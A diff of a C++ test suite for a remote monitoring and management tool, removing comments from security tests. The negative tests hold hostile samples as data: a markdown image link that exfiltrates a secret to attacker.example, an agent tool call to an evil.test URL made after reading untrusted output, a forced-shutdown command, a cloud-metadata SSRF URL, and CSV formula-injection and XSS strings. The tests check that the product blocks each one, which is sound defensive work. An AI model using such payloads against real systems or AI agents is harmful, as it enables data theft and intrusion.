@@ -31,7 +31,6 @@ TEST(RmmV7Test, ToolRiskAndPolicyEnforcement) {
     using namespace mass::rmm;
     EXPECT_GE(all_tool_specs().size(), 40u);
 
-    // Hybrid mode: read-only auto-executes, mutating & destructive require approval
     EXPECT_FALSE(policy_requires_approval("hybrid", "patch.scan"));
     EXPECT_FALSE(policy_requires_approval("hybrid", "inventory.hardware"));
     EXPECT_FALSE(policy_requires_approval("hybrid", "compliance.audit"));
@@ -39,11 +38,9 @@ TEST(RmmV7Test, ToolRiskAndPolicyEnforcement) {
     EXPECT_TRUE(policy_requires_approval("hybrid", "power.control", {{"mode", "shutdown"}}));
     EXPECT_TRUE(policy_requires_approval("hybrid", "software.uninstall", {{"package", "foo"}}));
 
-    // Dual-mode dynamic risk: monitoring.service_control status is ReadOnly, restart is Mutating
     EXPECT_FALSE(policy_requires_approval("hybrid", "monitoring.service_control", {{"operation", "status"}}));
     EXPECT_TRUE(policy_requires_approval("hybrid", "monitoring.service_control", {{"operation", "restart"}}));
 
-    // Strict requires approval for everything; Autonomous auto-executes everything
     EXPECT_TRUE(policy_requires_approval("strict", "patch.scan"));
     EXPECT_FALSE(policy_requires_approval("autonomous", "power.control", {{"mode", "shutdown"}}));
 }
@@ -120,7 +117,6 @@ TEST(RmmV7Test, ImmutableAuditChainAndTriggerProtection) {
     EXPECT_TRUE(ver.value("valid", false));
     EXPECT_EQ(ver.value("total_entries", 0), 2);
 
-    // Attempt raw SQL tampering — append-only triggers must abort UPDATE and DELETE
     sqlite3* raw = nullptr;
     ASSERT_EQ(sqlite3_open(db_path.string().c_str(), &raw), SQLITE_OK);
     char* err = nullptr;
@@ -144,7 +140,6 @@ TEST(RmmV7Test, ImmutableAuditChainAndTriggerProtection) {
 TEST(RmmV7Test, PredictiveMaintenanceDiskAndCpuAnomaly) {
     std::vector<mass::rmm::TelemetrySample> samples;
     const std::int64_t t0 = 1700000000;
-    // Disk grows +2% per day across 5 days (70% -> 80%), CPU steady around 20% then spikes to 95%
     for (int i = 0; i < 10; ++i) {
         mass::rmm::TelemetrySample s;
         s.timestamp_epoch = t0 + static_cast<std::int64_t>(i) * 43200; // 12h steps
@@ -226,9 +221,7 @@ TEST(RmmV7Test, SnmpV2cBerEncodeAndDecodeRoundTrip) {
     ASSERT_GT(pkt.size(), 20u);
     EXPECT_EQ(pkt[0], 0x30); // SEQUENCE
 
-    // Build a synthetic SNMP v2c GetResponse packet (PDU 0xA2) returning OCTET STRING "MASS-Router-OS"
     const std::string val = "MASS-Router-OS";
-    // OID 1.3.6.1.2.1.1.1.0 encoded: 2b 06 01 02 01 01 01 00
     std::vector<std::uint8_t> oid_tlv = {0x06, 0x08, 0x2b, 0x06, 0x01, 0x02, 0x01, 0x01, 0x01, 0x00};
     std::vector<std::uint8_t> val_tlv = {0x04, static_cast<std::uint8_t>(val.size())};
     val_tlv.insert(val_tlv.end(), val.begin(), val.end());
@@ -238,13 +231,11 @@ TEST(RmmV7Test, SnmpV2cBerEncodeAndDecodeRoundTrip) {
     std::vector<std::uint8_t> vblist = {0x30, static_cast<std::uint8_t>(varbind.size())};
     vblist.insert(vblist.end(), varbind.begin(), varbind.end());
 
-    // req-id = 4242 (0x1092), err=0, err-idx=0
     std::vector<std::uint8_t> pdu_body = {0x02, 0x02, 0x10, 0x92, 0x02, 0x01, 0x00, 0x02, 0x01, 0x00};
     pdu_body.insert(pdu_body.end(), vblist.begin(), vblist.end());
     std::vector<std::uint8_t> pdu = {0xA2, static_cast<std::uint8_t>(pdu_body.size())};
     pdu.insert(pdu.end(), pdu_body.begin(), pdu_body.end());
 
-    // version=1 (v2c), community="public"
     std::vector<std::uint8_t> msg_body = {0x02, 0x01, 0x01, 0x04, 0x06, 'p', 'u', 'b', 'l', 'i', 'c'};
     msg_body.insert(msg_body.end(), pdu.begin(), pdu.end());
     std::vector<std::uint8_t> resp = {0x30, static_cast<std::uint8_t>(msg_body.size())};
@@ -261,7 +252,6 @@ TEST(RmmV7Test, SignedAgentSelfUpdateVerification) {
     const auto kp = mass::crypto::generate_ed25519_keypair();
     ASSERT_TRUE(kp.has_value());
 
-    // Pin trusted release public key locally on the node (never passed in RPC params)
     mass::node::set_pinned_update_public_key_pem(kp->public_pem);
     mass::node::set_test_update_binary_path_override({});
 
@@ -272,7 +262,6 @@ TEST(RmmV7Test, SignedAgentSelfUpdateVerification) {
         ofs.write(bytes.data(), static_cast<std::streamsize>(bytes.size()));
     }
     const std::string sha = mass::crypto::sha256_hex(bytes);
-    // Compute ISO-8601 UTC expiry 30 days in the future
     const std::time_t exp_t = std::time(nullptr) + 30LL * 86400LL;
     std::tm exp_tm{};
 #ifdef _WIN32
@@ -293,7 +282,6 @@ TEST(RmmV7Test, SignedAgentSelfUpdateVerification) {
     ASSERT_TRUE(sig_bytes.has_value());
     const std::string sig_b64 = mass::crypto::base64_encode(*sig_bytes);
 
-    // Valid V7.1 signature + node-pinned key + SHA-256 passes
     const auto ok_res = mass::node::dispatch_rmm_action("agent.self_update", {
         {"product_id", "mast-operation-mesh"},
         {"version", "7.0.1"},
@@ -307,7 +295,6 @@ TEST(RmmV7Test, SignedAgentSelfUpdateVerification) {
     ASSERT_TRUE(ok_res.has_value());
     EXPECT_TRUE(ok_res->ok) << ok_res->error;
 
-    // Tampered SHA-256 rejected
     const auto bad_sha = mass::node::dispatch_rmm_action("agent.self_update", {
         {"product_id", "mast-operation-mesh"},
         {"version", "7.0.1"},
@@ -321,7 +308,6 @@ TEST(RmmV7Test, SignedAgentSelfUpdateVerification) {
     ASSERT_TRUE(bad_sha.has_value());
     EXPECT_FALSE(bad_sha->ok);
 
-    // Tampered signature rejected
     std::string tampered_sig = sig_b64;
     tampered_sig[0] = (tampered_sig[0] == 'A') ? 'B' : 'A';
     const auto bad_sig = mass::node::dispatch_rmm_action("agent.self_update", {
@@ -342,7 +328,6 @@ TEST(RmmV7Test, SignedAgentSelfUpdateVerification) {
     std::filesystem::remove(payload_path, ec);
 }
 
-// ==================== STAGE 1 NEGATIVE SECURITY TESTS ====================
 
 TEST(RmmV7Stage1GateTest, HybridBlocksChatShutdownWithoutApprovalAndAudits) {
     const auto db_path = make_temp_db("s1_chat_hybrid");
@@ -402,7 +387,6 @@ TEST(RmmV7Stage1GateTest, SchedulerCannotRunDestructiveJobOrShutdownScriptUnappr
             store.append_immutable_audit(req.actor, req.actor_role, req.action, req.node_id, req.approver, st, det);
         });
 
-    // 1. Scheduled power.control shutdown under Hybrid
     mass::rmm::ActionExecutionGate<bool>::Request r1;
     r1.node_id = "node-1";
     r1.action = "power.control";
@@ -416,7 +400,6 @@ TEST(RmmV7Stage1GateTest, SchedulerCannotRunDestructiveJobOrShutdownScriptUnappr
     EXPECT_FALSE(o1.executed);
     EXPECT_EQ(o1.verdict.decision, mass::rmm::PolicyDecision::PendingApproval);
 
-    // 2. Scheduled shell script containing shutdown /s or rm -rf -> classified Destructive & blocked
     mass::rmm::ActionExecutionGate<bool>::Request r2 = r1;
     r2.action = "shell.exec";
     r2.params = {{"command", "powershell -Command \"Stop-Computer -Force\""}};
@@ -470,19 +453,16 @@ TEST(RmmV7Stage1GateTest, DirectApiScriptsConsoleFilesKillBlockedInHybrid) {
 TEST(RmmV7Stage1GateTest, TechnicianAndAdminCannotLoosenGroupPolicyViaAutonomousRequest) {
     using namespace mass::rmm;
 
-    // Technician requesting autonomous on Hybrid group -> clamped to hybrid
     const auto v1 = enforce_policy("node-1", "power.control", {{"mode", "shutdown"}},
         "tech1", "chat", "technician", "hybrid", "autonomous");
     EXPECT_EQ(v1.effective_policy, "hybrid");
     EXPECT_EQ(v1.decision, PolicyDecision::PendingApproval);
 
-    // Technician requesting autonomous even on Autonomous group -> clamped to hybrid (Admin-only autonomous!)
     const auto v2 = enforce_policy("node-1", "power.control", {{"mode", "shutdown"}},
         "tech1", "chat", "technician", "autonomous", "autonomous");
     EXPECT_EQ(v2.effective_policy, "hybrid");
     EXPECT_EQ(v2.decision, PolicyDecision::PendingApproval);
 
-    // Admin requesting autonomous on Hybrid or Strict group -> clamped to group policy!
     const auto v3 = enforce_policy("node-1", "power.control", {{"mode", "shutdown"}},
         "admin", "chat", "admin", "hybrid", "autonomous");
     EXPECT_EQ(v3.effective_policy, "hybrid");
@@ -493,7 +473,6 @@ TEST(RmmV7Stage1GateTest, TechnicianAndAdminCannotLoosenGroupPolicyViaAutonomous
     EXPECT_EQ(v4.effective_policy, "strict");
     EXPECT_EQ(v4.decision, PolicyDecision::PendingApproval);
 
-    // Admin + Autonomous group policy -> AllowWithCountdown (>= 15s) for destructive shutdown
     const auto v5 = enforce_policy("node-1", "power.control", {{"mode", "shutdown"}, {"delay_sec", 0}},
         "admin", "chat", "admin", "autonomous", "autonomous");
     EXPECT_EQ(v5.effective_policy, "autonomous");
@@ -527,26 +506,20 @@ TEST(RmmV7Stage1GateTest, ApprovalTokenSingleUseHashBoundExpirableAndRoleChecked
     rec.expires_at_epoch = 1300;
     rec.consumed = false;
 
-    // 1. Expired token rejected
     EXPECT_FALSE(verify_and_consume_approval(rec, "node-1", "power.control", params, "admin", 1301).valid);
     EXPECT_FALSE(rec.consumed);
 
-    // 2. Parameter tampering rejected
     EXPECT_FALSE(verify_and_consume_approval(rec, "node-1", "power.control", {{"mode", "shutdown"}, {"delay_sec", 0}}, "admin", 1100).valid);
     EXPECT_FALSE(rec.consumed);
 
-    // 3. Unauthorized role (readonly) rejected
     EXPECT_FALSE(verify_and_consume_approval(rec, "node-1", "power.control", params, "readonly", 1100).valid);
     EXPECT_FALSE(rec.consumed);
 
-    // 4. Valid first use succeeds & marks consumed
     EXPECT_TRUE(verify_and_consume_approval(rec, "node-1", "power.control", params, "technician", 1100).valid);
     EXPECT_TRUE(rec.consumed);
 
-    // 5. Replay blocked
     EXPECT_FALSE(verify_and_consume_approval(rec, "node-1", "power.control", params, "admin", 1101).valid);
 
-    // 6. Technician cannot approve Admin-only agent.self_update
     ApprovalRecord admin_rec;
     admin_rec.action_id = "act_100";
     admin_rec.node_id = "node-1";
@@ -560,7 +533,6 @@ TEST(RmmV7Stage1GateTest, ApprovalTokenSingleUseHashBoundExpirableAndRoleChecked
 TEST(RmmV7Stage1GateTest, PromptInjectionUntrustedOriginAlwaysRequiresApprovalAndSanitizesMarkdown) {
     using namespace mass::rmm;
 
-    // Even Admin in Autonomous mode: tool call triggered after observing untrusted output MUST require approval
     const auto v = enforce_policy("node-1", "network.http_check", {{"url", "https://evil.test/leak"}},
         "admin", "chat_react", "admin", "autonomous", "autonomous", "", true);
     EXPECT_EQ(v.decision, PolicyDecision::PendingApproval);
@@ -570,7 +542,6 @@ TEST(RmmV7Stage1GateTest, PromptInjectionUntrustedOriginAlwaysRequiresApprovalAn
         "admin", "chat_react", "admin", "autonomous", "autonomous", "", true);
     EXPECT_EQ(v2.decision, PolicyDecision::PendingApproval);
 
-    // Markdown / HTML exfiltration sanitizer
     const std::string poisoned =
         "Here is the report:\n"
         "![exfil](https://attacker.example/p?secret=abc)\n"
@@ -586,7 +557,6 @@ TEST(RmmV7Stage1GateTest, PromptInjectionUntrustedOriginAlwaysRequiresApprovalAn
     EXPECT_NE(clean.find("Safe line: **CPU 12%**"), std::string::npos);
 }
 
-// ==================== STAGE 2 PERSISTENT PENDING POWER TESTS ====================
 
 TEST(RmmV7Stage2PendingPowerTest, PersistsAcrossRestartReconcilesAndDefensiveAbortEnforcesRbac) {
     const auto db_path = make_temp_db("s2_pending_power");
@@ -606,7 +576,6 @@ TEST(RmmV7Stage2PendingPowerTest, PersistsAcrossRestartReconcilesAndDefensiveAbo
         EXPECT_EQ(active[0].value("remaining_sec", 0), 60);
     }
 
-    // Reopen SQLite DB (simulates Master restart!) — scheduled power action MUST survive!
     {
         mass::storage::RmmStore store2(db_path);
         ASSERT_TRUE(store2.init_schema());
@@ -615,14 +584,12 @@ TEST(RmmV7Stage2PendingPowerTest, PersistsAcrossRestartReconcilesAndDefensiveAbo
         EXPECT_EQ(active2[0].value("id", static_cast<std::int64_t>(0)), pp_id);
         EXPECT_EQ(active2[0].value("remaining_sec", 0), 40);
 
-        // Node reconnect reconciliation: if node uptime is 5s while 30s elapsed -> host rebooted -> executed
         const int rec_cnt = store2.reconcile_node_reconnect_pending_power("node-alpha", 5, t_now + 30);
         EXPECT_EQ(rec_cnt, 1);
         const auto after_rec = store2.get_pending_power(pp_id);
         ASSERT_TRUE(after_rec.has_value());
         EXPECT_EQ(after_rec->value("status", ""), "executed");
 
-        // Second record expires after execute_at + 15s grace
         const auto pp2 = store2.create_pending_power("node-beta", "restart", 30, t_now + 30, "admin", "admin", "direct_api");
         ASSERT_GT(pp2, 0);
         EXPECT_EQ(store2.reconcile_expired_pending_power(t_now + 50), 1);
@@ -631,7 +598,6 @@ TEST(RmmV7Stage2PendingPowerTest, PersistsAcrossRestartReconcilesAndDefensiveAbo
         EXPECT_EQ(after_exp->value("status", ""), "reconciled_expired");
     }
 
-    // Defensive abort policy check: ReadOnly/ClientPortal DENIED cancel, Technician/Admin ALLOWED immediately even in Strict/Hybrid
     EXPECT_EQ(mass::rmm::enforce_policy("node-alpha", "power.control", {{"mode", "cancel"}},
         "viewer", "power_cancel", "readonly", "hybrid", "hybrid").decision, mass::rmm::PolicyDecision::Denied);
     EXPECT_EQ(mass::rmm::enforce_policy("node-alpha", "power.control", {{"mode", "cancel"}},
@@ -643,7 +609,6 @@ TEST(RmmV7Stage2PendingPowerTest, PersistsAcrossRestartReconcilesAndDefensiveAbo
     std::filesystem::remove(db_path, ec);
 }
 
-// ==================== STAGE 3 TENANT ISOLATION & AUTH HARDENING TESTS ====================
 
 TEST(RmmV7Stage3IsolationAndAuthTest, CrossTenantIsolationAndDefaultDeny) {
     const auto db_path = make_temp_db("s3_tenant_iso");
@@ -678,7 +643,6 @@ TEST(RmmV7Stage3IsolationAndAuthTest, CrossTenantIsolationAndDefaultDeny) {
     store.create_pending_power("node-alpha", "restart", 60, now_ep + 60, "admin", "admin", "chat");
     store.create_pending_power("node-beta", "shutdown", 60, now_ep + 60, "admin", "admin", "chat");
 
-    // Client A scope sees ONLY Client A data — ZERO Client B or unassigned leakage
     const auto ev_a = store.list_events(50, "", cid_a);
     ASSERT_EQ(ev_a.size(), 1u);
     EXPECT_EQ(ev_a[0].value("node_id", ""), "node-alpha");
@@ -695,7 +659,6 @@ TEST(RmmV7Stage3IsolationAndAuthTest, CrossTenantIsolationAndDefaultDeny) {
     ASSERT_EQ(pp_a.size(), 1u);
     EXPECT_EQ(pp_a[0].value("node_id", ""), "node-alpha");
 
-    // Default-deny (client_scope_id = -1 for unscoped client_portal) MUST return ZERO rows everywhere
     EXPECT_TRUE(store.list_events(50, "", -1).empty());
     EXPECT_TRUE(store.list_alerts("all", -1, 50).empty());
     EXPECT_TRUE(store.list_tickets(-1, 50).empty());
@@ -715,7 +678,6 @@ TEST(RmmV7Stage3IsolationAndAuthTest, ChannelSecretsNeverExposedAndApiKeyLifecyc
         {{"bot_token", "99999:SUPER_SECRET_BOT_TOKEN"}, {"chat_id", "-100123"}}, "warn");
     ASSERT_GT(ch_id, 0);
 
-    // Public list_channels() MUST NOT expose raw secrets
     const auto pub_channels = store.list_channels();
     ASSERT_EQ(pub_channels.size(), 1u);
     const std::string pub_dump = pub_channels.dump();
@@ -723,14 +685,12 @@ TEST(RmmV7Stage3IsolationAndAuthTest, ChannelSecretsNeverExposedAndApiKeyLifecyc
     EXPECT_FALSE(pub_channels[0].contains("config"));
     EXPECT_TRUE(pub_channels[0].value("configured", false));
 
-    // Internal delivery helper CAN read config_raw for server-side dispatch
     const auto internal_channels = store.list_channels_for_delivery();
     ASSERT_EQ(internal_channels.size(), 1u);
     const auto parsed_cfg = nlohmann::json::parse(internal_channels[0].value("config_raw", "{}"), nullptr, false);
     ASSERT_TRUE(parsed_cfg.is_object());
     EXPECT_EQ(parsed_cfg.value("bot_token", ""), "99999:SUPER_SECRET_BOT_TOKEN");
 
-    // API key lifecycle: create -> auth updates last_used_at -> rotate invalidates old -> revoke disables
     const std::string h1 = mass::crypto::sha256_hex("mass_k_old_key_123456");
     const auto kid = store.create_api_key("CI Runner", h1, "mass_k_old...", "technician", 0);
     ASSERT_GT(kid, 0);
@@ -766,7 +726,6 @@ TEST(RmmV7Stage3IsolationAndAuthTest, StrongPasswordPolicyRejectsWeakPasswords) 
     EXPECT_TRUE(mass::rmm::validate_strong_password("MastMesh2026Secure!", err));
 }
 
-// ==================== STAGE 4 AGENT, NETWORK & SECRET SECURITY TESTS ====================
 
 TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwap) {
     const auto kp = mass::crypto::generate_ed25519_keypair();
@@ -815,7 +774,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     const std::string sig_b64 = sign_v71(kp->private_pem, "mast-operation-mesh", "7.1.0", plat, arch, valid_exp);
     ASSERT_FALSE(sig_b64.empty());
 
-    // 1. NEGATIVE: Missing node-pinned public key MUST FAIL-CLOSED
     mass::node::set_pinned_update_public_key_pem("");
     mass::node::set_test_update_binary_path_override({});
     auto r_nokey = mass::node::dispatch_rmm_action("agent.self_update", {
@@ -826,7 +784,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     ASSERT_TRUE(r_nokey.has_value());
     EXPECT_FALSE(r_nokey->ok);
 
-    // 2. NEGATIVE (P0 ATTACK): Attacker supplies their own Ed25519 keypair + valid self-signed binary in params!
     const auto attacker_kp = mass::crypto::generate_ed25519_keypair();
     ASSERT_TRUE(attacker_kp.has_value());
     const std::string attacker_sig = sign_v71(attacker_kp->private_pem, "mast-operation-mesh", "7.1.0", plat, arch, valid_exp);
@@ -840,7 +797,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     ASSERT_TRUE(r_attacker_key.has_value());
     EXPECT_FALSE(r_attacker_key->ok) << "Attacker-supplied signing_public_key_pem in params MUST be rejected";
 
-    // 3. NEGATIVE: Caller-supplied target_binary_path MUST be rejected (prevents arbitrary file overwrite)
     auto r_bad_target = mass::node::dispatch_rmm_action("agent.self_update", {
         {"product_id", "mast-operation-mesh"}, {"version", "7.1.0"}, {"platform", plat},
         {"arch", arch}, {"expires_at", valid_exp}, {"sha256", sha},
@@ -850,7 +806,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     ASSERT_TRUE(r_bad_target.has_value());
     EXPECT_FALSE(r_bad_target->ok) << "Caller-supplied target_binary_path MUST be rejected";
 
-    // 4. NEGATIVE: Missing ed25519_sig_b64 MUST FAIL-CLOSED
     auto r_nosig = mass::node::dispatch_rmm_action("agent.self_update", {
         {"product_id", "mast-operation-mesh"}, {"version", "7.1.0"}, {"platform", plat},
         {"arch", arch}, {"expires_at", valid_exp}, {"sha256", sha},
@@ -859,7 +814,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     ASSERT_TRUE(r_nosig.has_value());
     EXPECT_FALSE(r_nosig->ok);
 
-    // 5. NEGATIVE: Tampered signature MUST FAIL-CLOSED
     std::string bad_sig = sig_b64;
     bad_sig[0] = (bad_sig[0] == 'A') ? 'B' : 'A';
     auto r_badsig = mass::node::dispatch_rmm_action("agent.self_update", {
@@ -870,7 +824,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     ASSERT_TRUE(r_badsig.has_value());
     EXPECT_FALSE(r_badsig->ok);
 
-    // 6. NEGATIVE: Downgrade (6.9.0 <= compile-time 7.0.0) even with spoofed current_version="0.0.1" MUST be blocked!
     const std::string down_sig = sign_v71(kp->private_pem, "mast-operation-mesh", "6.9.0", plat, arch, valid_exp);
     auto r_down = mass::node::dispatch_rmm_action("agent.self_update", {
         {"product_id", "mast-operation-mesh"}, {"version", "6.9.0"}, {"current_version", "0.0.1"},
@@ -880,7 +833,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     ASSERT_TRUE(r_down.has_value());
     EXPECT_FALSE(r_down->ok) << "Spoofed current_version MUST NOT bypass compile-time SemVer anti-downgrade";
 
-    // 7. NEGATIVE: Wrong product_id, wrong platform, wrong arch, expired manifest, >180d manifest MUST fail
     const std::string wrong_prod_sig = sign_v71(kp->private_pem, "other-product", "7.1.0", plat, arch, valid_exp);
     EXPECT_FALSE(mass::node::dispatch_rmm_action("agent.self_update", {
         {"product_id", "other-product"}, {"version", "7.1.0"}, {"platform", plat}, {"arch", arch},
@@ -913,7 +865,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
         {"expires_at", too_far_exp}, {"sha256", sha}, {"ed25519_sig_b64", toofar_sig}, {"package_path", pkg_file.string()}
     })->ok);
 
-    // 8. NEGATIVE: Unsafe HTTP/SSRF download_url blocked
     mass::rmm::AgentUpdateManifestV71 ssrf_m;
     ssrf_m.product_id = "mast-operation-mesh";
     ssrf_m.version = "7.1.0";
@@ -925,7 +876,6 @@ TEST(RmmV7Stage4SecurityTest, AgentSelfUpdateFailClosedAntiDowngradeAndAtomicSwa
     ssrf_m.download_url = "http://169.254.169.254/latest/meta-data";
     EXPECT_FALSE(mass::rmm::verify_agent_update_manifest_v71(ssrf_m, kp->public_pem, "7.0.0", plat, arch).ok);
 
-    // 9. POSITIVE: Valid signed V7.1 v7.1.0 succeeds using node-pinned key & in-process test binary override
     mass::node::set_test_update_binary_path_override(target_bin);
     auto r_ok = mass::node::dispatch_rmm_action("agent.self_update", {
         {"product_id", "mast-operation-mesh"}, {"version", "7.1.0"}, {"platform", plat},
@@ -956,7 +906,6 @@ TEST(RmmV7Stage4SecurityTest, DpapiSecretEncryptionAndPlaintextMigration) {
     ASSERT_TRUE(dec.has_value());
     EXPECT_EQ(*dec, secret);
 
-    // Migration test: insert legacy plaintext rows directly into SQLite, reopen store, verify encrypted at rest
     const auto db_path = make_temp_db("s4_dpapi_migration");
     {
         mass::storage::RmmStore store(db_path);
@@ -973,12 +922,10 @@ TEST(RmmV7Stage4SecurityTest, DpapiSecretEncryptionAndPlaintextMigration) {
         ASSERT_EQ(sqlite3_exec(raw_db, ins, nullptr, nullptr, nullptr), SQLITE_OK);
         sqlite3_close(raw_db);
     }
-    // Reopen RmmStore -> init_schema() automatically migrates legacy plaintext secrets
     {
         mass::storage::RmmStore store(db_path);
         ASSERT_TRUE(store.init_schema());
 
-        // Internal delivery/sync APIs still decrypt properly
         const auto chs = store.list_channels_for_delivery();
         ASSERT_EQ(chs.size(), 1u);
         EXPECT_NE(chs[0].value("config_raw", "").find("LEGACY_PLAIN"), std::string::npos);
@@ -987,11 +934,9 @@ TEST(RmmV7Stage4SecurityTest, DpapiSecretEncryptionAndPlaintextMigration) {
         ASSERT_EQ(psas.size(), 1u);
         EXPECT_EQ(psas[0].value("api_token", ""), "LEGACY_JIRA_API_TOKEN");
 
-        // Public APIs MUST NOT expose secrets
         EXPECT_EQ(store.list_channels().dump().find("LEGACY_PLAIN"), std::string::npos);
         EXPECT_EQ(store.list_psa_integrations().dump().find("LEGACY_JIRA_API_TOKEN"), std::string::npos);
     }
-    // Verify raw SQLite columns on disk are encrypted (no plaintext remaining!)
     {
         sqlite3* raw_db = nullptr;
         ASSERT_EQ(sqlite3_open(db_path.string().c_str(), &raw_db), SQLITE_OK);
@@ -1036,14 +981,12 @@ TEST(RmmV7Stage4SecurityTest, SsrfValidationBlocksPrivateLoopbackAndMetadata) {
 }
 
 TEST(RmmV7Stage4SecurityTest, ParserHardeningSnmpBerAndCompetitorCsvXss) {
-    // 1. Corrupt / truncated / oversized SNMP BER frames never crash and return ok=false
     EXPECT_FALSE(mass::rmm::decode_snmp_v2c_response({}).ok);
     EXPECT_FALSE(mass::rmm::decode_snmp_v2c_response({0x30, 0x84, 0xFF, 0xFF, 0xFF, 0xFF}).ok);
     EXPECT_FALSE(mass::rmm::decode_snmp_v2c_response({0x30, 0x05, 0x02, 0x01, 0x01, 0x04, 0x7F}).ok);
     std::vector<std::uint8_t> huge_pkt(70000, 0x30);
     EXPECT_FALSE(mass::rmm::decode_snmp_v2c_response(huge_pkt).ok);
 
-    // 2. CSV with XSS tags and Excel formula injection sanitized
     const std::string hostile_csv =
         "Customer,Site,Device Name,IP Address,Operating System\n"
         "=CMD|' /C calc'!A0,<script>alert(1)</script>HQ,<img src=x onerror=alert(1)>PC-01,10.0.0.2,Windows 11\n";
@@ -1053,15 +996,12 @@ TEST(RmmV7Stage4SecurityTest, ParserHardeningSnmpBerAndCompetitorCsvXss) {
     EXPECT_EQ(rows[0].site.find("<script>"), std::string::npos);
     EXPECT_NE(rows[0].client[0], '=');
 
-    // 3. Oversized payload (> 2 MB) rejected cleanly
     const std::string huge_csv(2 * 1024 * 1024 + 128, 'A');
     EXPECT_TRUE(mass::rmm::parse_competitor_rmm_export(huge_csv, "csv").empty());
 }
 
-// ==================== STAGE 5 CORE FLEET OPERATIONS TESTS ====================
 
 TEST(RmmV7Stage5CoreFeaturesTest, PredictiveHealthRequiresMinimumSamplesAndTimeSpan) {
-    // Only 4 samples over 3 minutes with sharp RAM jump -> MUST NOT extrapolate bogus 29.8%/h slope!
     std::vector<mass::rmm::TelemetrySample> short_samples;
     const std::int64_t t0 = 1750000000;
     for (int i = 0; i < 4; ++i) {
@@ -1073,7 +1013,6 @@ TEST(RmmV7Stage5CoreFeaturesTest, PredictiveHealthRequiresMinimumSamplesAndTimeS
     EXPECT_EQ(rep_short.ram_slope_pct_per_hour, 0.0);
     EXPECT_TRUE(rep_short.to_json()["health_score"].is_null());
 
-    // 6 samples spanning only 5 minutes -> STILL insufficient time span (< 30 min)
     std::vector<mass::rmm::TelemetrySample> narrow_samples;
     for (int i = 0; i < 6; ++i) {
         narrow_samples.push_back({t0 + i * 60, 20.0, 50.0 + i * 2.0, 60.0, 45.0, 48.0});
@@ -1082,7 +1021,6 @@ TEST(RmmV7Stage5CoreFeaturesTest, PredictiveHealthRequiresMinimumSamplesAndTimeS
     EXPECT_FALSE(rep_narrow.sufficient_data);
     EXPECT_EQ(rep_narrow.status, "collecting_data");
 
-    // 8 samples spanning 70 minutes (10 min intervals) -> READY with accurate slope
     std::vector<mass::rmm::TelemetrySample> good_samples;
     for (int i = 0; i < 8; ++i) {
         good_samples.push_back({t0 + i * 600, 20.0, 65.0 + i * 0.5, 55.0, 45.0, 48.0});
@@ -1102,25 +1040,21 @@ TEST(RmmV7Stage5CoreFeaturesTest, AlertRoutingQuietHoursPatchScheduleAndChecklis
     EXPECT_FALSE(severity_meets_minimum("info", "warn"));
     EXPECT_FALSE(severity_meets_minimum("warn", "critical"));
 
-    // Quiet hours wraparound (22:00 - 07:00 UTC)
     EXPECT_TRUE(is_in_quiet_hours(23, 22, 7));
     EXPECT_TRUE(is_in_quiet_hours(3, 22, 7));
     EXPECT_FALSE(is_in_quiet_hours(12, 22, 7));
     EXPECT_FALSE(is_in_quiet_hours(23, -1, -1));
 
-    // Patch schedule matching
     EXPECT_TRUE(matches_patch_schedule("Tue 03:00", 2, 3));
     EXPECT_FALSE(matches_patch_schedule("Tue 03:00", 3, 3));
     EXPECT_FALSE(matches_patch_schedule("Tue 03:00", 2, 4));
     EXPECT_TRUE(matches_patch_schedule("Daily 02:00", 5, 2));
     EXPECT_FALSE(matches_patch_schedule("off", 2, 3));
 
-    // Compliance output explicitly labeled as internal checklist (NOT certification)
     const auto chk = evaluate_compliance_frameworks({{"mtls_enforced", true}});
     EXPECT_EQ(chk.value("assessment_type", ""), "internal_control_checklist");
     EXPECT_NE(chk.value("disclaimer", "").find("not constitute"), std::string::npos);
 
-    // Channel enable/disable toggle filters delivery list
     const auto db_path = make_temp_db("s5_channel_toggle");
     mass::storage::RmmStore store(db_path);
     ASSERT_TRUE(store.init_schema());
@@ -1135,7 +1069,6 @@ TEST(RmmV7Stage5CoreFeaturesTest, AlertRoutingQuietHoursPatchScheduleAndChecklis
     std::filesystem::remove(db_path, ec);
 }
 
-// ==================== STAGE 7 DATA, RESILIENCE & OPS TESTS ====================
 
 TEST(RmmV7Stage7ResilienceTest, SchemaVersionWalMaintenanceOnlineBackupAndLogMasking) {
     const auto db_path = make_temp_db("s7_resilience");
@@ -1147,7 +1080,6 @@ TEST(RmmV7Stage7ResilienceTest, SchemaVersionWalMaintenanceOnlineBackupAndLogMas
     ASSERT_TRUE(store.init_schema());
     EXPECT_EQ(store.schema_version(), 7);
 
-    // Insert old (30 days ago) and recent telemetry samples; maintenance(30, 14) must prune old and retain recent
     const auto now_ep = std::chrono::duration_cast<std::chrono::seconds>(
         std::chrono::system_clock::now().time_since_epoch()).count();
     store.append_telemetry_sample("node-res", {now_ep - 30 * 86400, 10.0, 20.0, 30.0, 40.0, 45.0});
@@ -1159,7 +1091,6 @@ TEST(RmmV7Stage7ResilienceTest, SchemaVersionWalMaintenanceOnlineBackupAndLogMas
     EXPECT_EQ(mres.value("pruned_telemetry", 0), 1);
     EXPECT_EQ(store.get_telemetry_history("node-res", 10).size(), 1u);
 
-    // SQLite Online Backup API creates a valid, readable snapshot containing our data
     const auto bres = store.create_backup_snapshot(bkp_dir);
     ASSERT_TRUE(bres.value("ok", false));
     EXPECT_GT(bres.value("bytes", static_cast<std::uint64_t>(0)), 0u);
@@ -1172,7 +1103,6 @@ TEST(RmmV7Stage7ResilienceTest, SchemaVersionWalMaintenanceOnlineBackupAndLogMas
